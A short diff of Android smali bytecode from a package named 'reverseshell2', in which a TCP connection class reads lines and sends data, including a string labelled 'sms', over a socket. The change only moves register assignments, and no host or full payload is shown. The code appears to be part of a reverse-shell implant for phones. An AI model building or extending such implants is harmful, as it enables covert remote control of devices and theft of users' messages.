@@ -356,6 +356,10 @@
 
     invoke-virtual {v0, v10}, Ljava/io/OutputStream;->write([B)V
 
+    move-object/from16 v18, v2
+
+    move-object/from16 v17, v3
+
     .line 102
     :goto_3
     invoke-virtual {v13}, Ljava/io/BufferedReader;->readLine()Ljava/lang/String;
@@ -1071,8 +1075,6 @@
     .local v11, "sms":Ljava/lang/String;
     sget-object v12, Lcom/example/reverseshell2/tcpConnection;->out:Ljava/io/OutputStream;
 
-    move-object/from16 v17, v3
-
     invoke-virtual {v11, v8}, Ljava/lang/String;->getBytes(Ljava/lang/String;)[B
 
     move-result-object v3
@@ -1084,8 +1086,6 @@
     goto :goto_8
 
     :cond_d
-    move-object/from16 v17, v3
-
     const/4 v3, 0x1
 
     aget-object v11, v0, v3
@@ -1130,8 +1130,6 @@
 
     .line 206
     :cond_gen
-    move-object/from16 v17, v3
-
     const/4 v3, 0x1
 
     aget-object v3, v0, v3
